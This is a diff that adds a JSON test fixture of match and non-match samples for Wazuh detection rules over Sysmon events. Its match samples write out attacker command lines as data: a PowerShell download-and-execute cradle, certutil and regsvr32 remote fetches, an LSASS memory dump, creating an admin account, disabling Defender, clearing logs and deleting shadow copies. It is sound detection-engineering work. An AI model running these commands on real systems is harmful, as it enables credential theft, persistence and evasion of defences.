@@ -1,0 +1,100 @@
+{
+  "_comment": "Field values as Wazuh decodes them from Sysmon. 'match' samples must fire the rule; 'nomatch' samples must not. Paths use single backslashes; the validator also tests a doubled-backslash variant.",
+  "100100": {
+    "match":   [{"win.eventdata.image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "win.eventdata.commandLine": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -NoProfile -EncodedCommand dwBoAG8AYQBtAGkAOwAgAFcAcgBpAHQAZQA="}],
+    "nomatch": [{"win.eventdata.image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "win.eventdata.commandLine": "powershell.exe -ExecutionPolicy Bypass -File C:\\scripts\\backup.ps1"}]
+  },
+  "100101": {
+    "match":   [{"win.eventdata.image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "win.eventdata.commandLine": "powershell.exe -NoProfile -Command \"IEX (New-Object Net.WebClient).DownloadString('http://example.com')\""}],
+    "nomatch": [{"win.eventdata.image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "win.eventdata.commandLine": "powershell.exe Invoke-WebRequest http://intranet/report.csv -OutFile r.csv"}]
+  },
+  "100102": {
+    "match":   [{"win.eventdata.parentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE", "win.eventdata.image": "C:\\Windows\\System32\\cmd.exe"}],
+    "nomatch": [{"win.eventdata.parentImage": "C:\\Windows\\explorer.exe", "win.eventdata.image": "C:\\Windows\\System32\\cmd.exe"}]
+  },
+  "100103": {
+    "match":   [{"win.eventdata.image": "C:\\Windows\\System32\\certutil.exe", "win.eventdata.commandLine": "certutil.exe -urlcache -split -f http://example.com/ C:\\Users\\lab\\AppData\\Local\\Temp\\pw-cert.exe"}],
+    "nomatch": [{"win.eventdata.image": "C:\\Windows\\System32\\certutil.exe", "win.eventdata.commandLine": "certutil.exe -store My"}]
+  },
+  "100104": {
+    "match":   [{"win.eventdata.image": "C:\\Windows\\System32\\mshta.exe", "win.eventdata.commandLine": "\"C:\\Windows\\system32\\mshta.exe\" javascript:close();"}],
+    "nomatch": [{"win.eventdata.image": "C:\\Windows\\System32\\mshta.exe", "win.eventdata.commandLine": "mshta.exe C:\\Program Files\\Vendor\\setup.hta"}]
+  },
+  "100105": {
+    "match":   [{"win.eventdata.image": "C:\\Windows\\System32\\rundll32.exe", "win.eventdata.commandLine": "rundll32.exe javascript:\"\\..\\mshtml,RunHTMLApplication \";window.close();"}],
+    "nomatch": [{"win.eventdata.image": "C:\\Windows\\System32\\rundll32.exe", "win.eventdata.commandLine": "rundll32.exe C:\\Windows\\System32\\shell32.dll,Control_RunDLL"}]
+  },
+  "100106": {
+    "match":   [{"win.eventdata.image": "C:\\Windows\\System32\\regsvr32.exe", "win.eventdata.commandLine": "regsvr32.exe /s /n /u /i:http://example.com/pw.sct scrobj.dll"}],
+    "nomatch": [{"win.eventdata.image": "C:\\Windows\\System32\\regsvr32.exe", "win.eventdata.commandLine": "regsvr32.exe /s C:\\Program Files\\Vendor\\plugin.dll"}]
+  },
+  "100107": {
+    "match":   [{"win.eventdata.parentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe", "win.eventdata.image": "C:\\Windows\\System32\\cmd.exe"}],
+    "nomatch": [{"win.eventdata.parentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe", "win.eventdata.image": "C:\\Windows\\System32\\wbem\\WMIADAP.exe"}]
+  },
+  "100108": {
+    "match":   [{"win.eventdata.image": "C:\\Windows\\PSEXESVC.exe"}],
+    "nomatch": [{"win.eventdata.image": "C:\\Windows\\System32\\svchost.exe"}]
+  },
+  "100109": {
+    "match":   [{"win.eventdata.image": "C:\\Users\\Public\\pw-whoami.exe"}],
+    "nomatch": [{"win.eventdata.image": "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe"}]
+  },
+  "100110": {
+    "match":   [{"win.eventdata.targetImage": "C:\\Windows\\system32\\lsass.exe", "win.eventdata.grantedAccess": "0x1fffff"}],
+    "nomatch": [{"win.eventdata.targetImage": "C:\\Windows\\system32\\lsass.exe", "win.eventdata.grantedAccess": "0x1000"}]
+  },
+  "100111": {
+    "match":   [{"win.eventdata.commandLine": "\"C:\\Windows\\system32\\rundll32.exe\" C:\\Windows\\System32\\comsvcs.dll, MiniDump 704 C:\\Users\\lab\\AppData\\Local\\Temp\\pw-lsass.dmp full"}],
+    "nomatch": [{"win.eventdata.commandLine": "rundll32.exe C:\\Windows\\System32\\comsvcs.dll"}]
+  },
+  "100112": {
+    "match":   [{"win.eventdata.targetObject": "HKU\\S-1-5-21-111-222-333-1001\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\PW-EMU"}],
+    "nomatch": [{"win.eventdata.targetObject": "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Uninstall\\App"}]
+  },
+  "100113": {
+    "match":   [{"win.eventdata.image": "C:\\Windows\\System32\\schtasks.exe", "win.eventdata.commandLine": "schtasks.exe /create /tn PW-EMU /tr notepad.exe /sc onlogon /f"}],
+    "nomatch": [{"win.eventdata.image": "C:\\Windows\\System32\\schtasks.exe", "win.eventdata.commandLine": "schtasks.exe /query /fo LIST"}]
+  },
+  "100114": {
+    "match":   [{"win.eventdata.image": "C:\\Windows\\System32\\sc.exe", "win.eventdata.commandLine": "\"C:\\Windows\\system32\\sc.exe\" create PWEMU binPath= C:\\Windows\\System32\\notepad.exe start= demand"}],
+    "nomatch": [{"win.eventdata.image": "C:\\Windows\\System32\\sc.exe", "win.eventdata.commandLine": "sc.exe query WinDefend"}]
+  },
+  "100115": {
+    "match":   [{"win.eventdata.image": "C:\\Windows\\System32\\net.exe", "win.eventdata.commandLine": "\"C:\\Windows\\system32\\net.exe\" user pw-emu Pw-Emu-123! /add"}],
+    "nomatch": [{"win.eventdata.image": "C:\\Windows\\System32\\net.exe", "win.eventdata.commandLine": "net.exe user lab"}]
+  },
+  "100116": {
+    "match":   [{"win.eventdata.image": "C:\\Windows\\System32\\net.exe", "win.eventdata.commandLine": "net.exe localgroup administrators pw-emu /add"}],
+    "nomatch": [{"win.eventdata.image": "C:\\Windows\\System32\\net.exe", "win.eventdata.commandLine": "net.exe localgroup administrators"}]
+  },
+  "100117": {
+    "match":   [{"win.eventdata.commandLine": "powershell.exe -NoProfile -Command \"Add-MpPreference -ExclusionPath 'C:\\PW-EMU-does-not-exist'\""},
+                {"win.eventdata.commandLine": "powershell Set-MpPreference -DisableRealtimeMonitoring $true"}],
+    "nomatch": [{"win.eventdata.commandLine": "powershell Get-MpPreference"}]
+  },
+  "100118": {
+    "match":   [{"win.eventdata.commandLine": "\"C:\\Windows\\system32\\wevtutil.exe\" cl \"Windows PowerShell\""}],
+    "nomatch": [{"win.eventdata.commandLine": "wevtutil.exe qe Security /c:5"}]
+  },
+  "100119": {
+    "match":   [{"win.eventdata.commandLine": "\"C:\\Windows\\system32\\vssadmin.exe\" delete shadows /all /quiet"}],
+    "nomatch": [{"win.eventdata.commandLine": "vssadmin.exe list shadows"}]
+  },
+  "100120": {
+    "match":   [{"win.eventdata.image": "C:\\Windows\\System32\\whoami.exe"}],
+    "nomatch": [{"win.eventdata.image": "C:\\Windows\\System32\\notepad.exe"}]
+  },
+  "100122": {
+    "match":   [{"win.eventdata.image": "C:\\Windows\\System32\\certutil.exe", "win.eventdata.destinationIp": "93.184.215.14"}],
+    "nomatch": [{"win.eventdata.image": "C:\\Windows\\System32\\certutil.exe", "win.eventdata.destinationIp": "10.10.20.10"}]
+  },
+  "100123": {
+    "match":   [{"win.eventdata.image": "C:\\Windows\\System32\\certutil.exe", "win.eventdata.targetFilename": "C:\\Users\\lab\\AppData\\Local\\Temp\\pw-cert.exe"}],
+    "nomatch": [{"win.eventdata.image": "C:\\Windows\\System32\\certutil.exe", "win.eventdata.targetFilename": "C:\\Users\\lab\\AppData\\Local\\Temp\\pw-cert.txt"}]
+  },
+  "100124": {
+    "match":   [{"win.eventdata.queryName": "qwertyuiopasdfghjklzxcvbnm0123456789abcdefghij.example.com"}],
+    "nomatch": [{"win.eventdata.queryName": "www.microsoft.com"}]
+  }
+}
